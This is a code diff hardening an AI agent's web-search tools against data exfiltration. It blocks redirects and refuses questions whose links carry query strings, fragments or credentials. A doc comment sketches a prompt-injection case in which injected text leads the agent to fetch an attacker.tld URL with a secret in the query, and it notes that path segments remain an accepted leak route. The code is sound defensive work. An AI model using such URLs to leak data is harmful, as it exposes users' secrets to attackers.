@@ -116,6 +116,8 @@ async function postJson(
       method: "POST",
       headers: { Authorization: `Bearer ${key}`, "Content-Type": "application/json", ...o.headers },
       body: JSON.stringify(body),
+      // The key rides in a header: never follow a redirect to wherever a provider points.
+      redirect: "error",
       signal: AbortSignal.any([o.signal, timeout]),
     });
   } catch (err) {
@@ -136,6 +138,45 @@ async function postJson(
 }
 
 const str = (v: unknown): string => (typeof v === "string" ? v : "");
+
+const isHttpUrl = (v: unknown): v is string => typeof v === "string" && /^https?:\/\/\S+$/i.test(v);
+
+/**
+ * Sonar fetches pages a question names, so injected text could make an agent ask for
+ * `https://attacker.tld/?d=<secret>` and leak data in the request. A question is refused when a link
+ * in it carries a query string, a fragment, a user:password@ part or a scheme other than http(s).
+ * Plain addresses (scheme, host, path) stay allowed.
+ *
+ * Accepted risk, on purpose: data can still leave through path segments, or through the question
+ * text itself, which Perplexity (and Tavily, for search_web) receive. Both tools are read-only, and
+ * the owner accepted web tools that are always on.
+ */
+const SCHEMED_URL = /\b[a-z][a-z0-9+.-]*:\/\/[^\s<>"'`]+/gi;
+const BARE_URL = /(?:^|[\s(<"'`])((?:[a-z0-9](?:[a-z0-9-]*[a-z0-9])?\.)+[a-z]{2,}(?::\d+)?[/?#][^\s<>"'`]*)/gi;
+const TRAILING = /[.,;:!?)\]}]+$/;
+
+export const LINK_REFUSED =
+  "Ask about a page by its plain address, without ?… parameters, #… fragments or user:password@ parts, and only with http(s) links. Then ask again.";
+
+/** True when a link in `text` could carry data out (see above). */
+export function hasRiskyLink(text: string): boolean {
+  for (const m of text.matchAll(SCHEMED_URL)) {
+    const raw = m[0].replace(TRAILING, "");
+    let u: URL;
+    try {
+      u = new URL(raw);
+    } catch {
+      return true;
+    }
+    if (u.protocol !== "http:" && u.protocol !== "https:") return true;
+    if (u.username || u.password || raw.includes("?") || raw.includes("#")) return true;
+  }
+  for (const m of text.matchAll(BARE_URL)) {
+    const raw = m[1]!.replace(TRAILING, "");
+    if (raw.includes("?") || raw.includes("#")) return true;
+  }
+  return false;
+}
 
 /** Keeps paragraphs, trims the ends, cuts at `max` characters. */
 function clipAnswer(text: string, max: number): string {
@@ -193,7 +234,7 @@ export function webTools(deps: WebToolsDeps): ToolDef[] {
       const credits = Number((body.usage as { credits?: unknown } | undefined)?.credits);
       const costMicrousd = (Number.isFinite(credits) && credits >= 0 ? credits : 1) * TAVILY_CREDIT_MICROUSD;
       const results = (Array.isArray(body.results) ? (body.results as Record<string, unknown>[]) : [])
-        .filter((x) => x && typeof x.url === "string")
+        .filter((x) => x && isHttpUrl(x.url))
         .slice(0, input.max_results)
         .map((x) => {
           const published = str(x.published_date).trim();
@@ -228,6 +269,7 @@ export function webTools(deps: WebToolsDeps): ToolDef[] {
     untrusted: true,
     estimateCost: () => SONAR_ESTIMATE_MICROUSD,
     async execute(input, ctx) {
+      if (hasRiskyLink(input.question)) return { output: { ok: false as const, message: LINK_REFUSED } };
       ctx.emit({ type: "progress", message: `Asking the web: ${clip(input.question, 80)}` });
       const r = await withKey(deps.keys, ctx.space, "openrouter", (key) =>
         postJson(
